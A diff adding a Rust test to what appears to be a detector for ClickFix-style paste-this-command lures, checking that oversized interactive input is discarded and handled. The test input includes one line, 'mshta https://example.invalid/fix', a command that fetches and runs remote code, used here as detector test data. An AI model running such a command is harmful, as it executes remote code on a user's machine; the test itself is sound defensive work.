@@ -89,6 +89,26 @@ fn interactive_help_does_not_consume_a_payload() {
 }
 
 #[test]
+fn interactive_oversized_input_discards_pending_payload_and_continues() {
+    let input = format!(
+        "\"unfinished\n{}\nmshta https://example.invalid/fix\nexit\n",
+        "a".repeat(clickfix_detect::MAX_DETECTOR_INPUT_BYTES)
+    );
+    let output = run_interactive(&input, &["--kind", "command"]);
+    assert!(output.status.success());
+    assert_eq!(
+        String::from_utf8(output.stdout)
+            .unwrap()
+            .matches("Verdict:")
+            .count(),
+        1
+    );
+    assert!(String::from_utf8(output.stderr)
+        .unwrap()
+        .contains("detector input exceeds"));
+}
+
+#[test]
 fn allow_network_still_blocks_private_destinations() {
     let output = detector_command()
         .args([
